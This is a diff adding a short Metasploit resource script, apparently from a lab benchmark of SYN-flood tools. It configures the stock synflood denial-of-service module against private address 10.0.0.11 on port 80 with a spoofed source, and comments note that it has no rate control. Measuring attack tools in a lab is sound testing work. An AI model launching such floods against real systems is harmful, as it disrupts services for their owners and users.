@@ -1,0 +1,11 @@
+# Tool 3 alternative — the stock Metasploit module, for reference.
+# NOTE: NUM bounds the packet count but there is NO rate control, so this
+# run is NOT rate-matched to the other tools. Use 03_msf_syn.rb for the
+# matched run; keep this only to show the module's default behaviour and
+# to record how its rate differs (checklist: "note anything odd").
+use auxiliary/dos/tcp/synflood
+set RHOST 10.0.0.11
+set RPORT 80
+set NUM 3000
+set SHOST 10.0.0.99
+run
